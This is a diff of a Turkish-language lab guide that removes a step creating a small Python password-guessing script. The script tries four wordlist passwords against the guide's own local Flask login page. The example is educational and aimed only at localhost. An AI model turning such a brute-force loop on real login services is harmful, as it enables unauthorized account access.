@@ -108,36 +108,12 @@ if __name__ == "__main__":
     app.run(host="127.0.0.1", port=5000, debug=True)
 PY
 
-4. attacker.py dosyasını oluştur (tam içerik aşağı)
-cat > attacker.py <<'PY'
-import requests
-import time
-
-URL = "http://127.0.0.1:5000/login"
-wordlist = ["1234", "password", "letmein", "s3cureP@ssw0rd"]  # küçük, eğitim amaçlı liste
-
-s = requests.Session()
-
-for pw in wordlist:
-    data = {"username": "testuser", "password": pw}
-    try:
-        r = s.post(URL, data=data, timeout=5)
-    except Exception as e:
-        print("İstek hatası:", e)
-        break
-    print(f"Tried {pw}: {r.status_code} — length {len(r.text)}")
-    if "Hoşgeldin" in r.text or "Logout" in r.text:
-        print("Başarılı giriş!", pw)
-        break
-    # etik eğitim: yavaş dene
-    time.sleep(1.5)
-PY
 
 5. Dosyaların oluştuğunu doğrula
 ls -la
 
 6. Server'ı çalıştır (ayrı terminal açmak daha rahat)
-# Eğer aynı terminalde kalmak istersen bu satırı çalıştır. Aksi halde yeni terminalde yap.
+- Eğer aynı terminalde kalmak istersen bu satırı çalıştır. Aksi halde yeni terminalde yap.
 python3 app.py 
 
 ## Example Test 
